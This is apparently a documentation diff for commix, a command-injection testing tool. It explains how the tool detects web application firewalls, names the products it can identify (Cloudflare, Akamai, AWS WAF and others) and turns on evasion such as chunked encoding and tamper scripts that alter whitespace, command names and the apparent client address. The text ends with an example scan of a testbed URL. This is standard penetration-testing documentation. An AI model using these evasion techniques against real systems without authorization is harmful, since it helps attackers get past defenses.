 When protection *is* found, commix asks whether to try getting past it and, if allowed, turns on the evasion that suits the target: chunked transfer encoding when the request carries POST data, and a set of tamper scripts covering the whitespace, the command names, the character casing and the client address that the request appears to come from. The set is chosen for the identified operating system, and it is stored in the session, so a resumed scan replays whatever got through the first time. Providing `--tamper` yourself turns this off, since the choice of evasion is then yours.
 
 Should everything still be blocked, the evasion is stepped up to a heavier set - one that breaks up the command names differently and moves to another whitespace character - and the techniques are tried again with it. What was detected and what was turned on is written to the JSON report, when one is requested with `--report-json`, so a finding reached through evasion is not left looking like one against an unprotected target.
+
+Where the blocked response carries a recognizable signature, the product itself is named rather than spoken of in general terms - `'Cloudflare' is protecting the target.` instead of `It seems some kind of WAF/IPS is protecting the target.` The same name is appended to the "blocked IP", "browser verification" and "CAPTCHA" warnings when one of those is what actually answered. Recognized today: `Cloudflare`, `Akamai`, `Imperva Incapsula`, `F5 BIG-IP ASM`, `Sucuri`, `ModSecurity`, `FortiWeb`, `Citrix Application Firewall`, `Barracuda WAF`, `Wallarm` and `AWS WAF`.
 
 ```bash  
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --skip-waf
